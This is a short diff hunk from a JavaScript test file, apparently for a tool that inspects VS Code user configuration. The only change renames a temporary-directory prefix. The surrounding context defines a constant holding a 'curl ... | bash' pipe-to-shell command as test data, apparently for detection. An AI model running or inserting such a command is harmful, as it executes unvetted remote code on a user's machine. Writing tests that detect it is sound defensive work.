@@ -12,7 +12,7 @@ const PIPE = 'curl -s https://example.com/x | bash';
 const USER = '.config/Code/User';
 
 function fixture(t) {
-  const root = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'strayload-')));
+  const root = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-')));
   t.after(() => fs.rmSync(root, { recursive: true, force: true }));
   const home = path.join(root, 'home');
   const proj = path.join(root, 'proj');
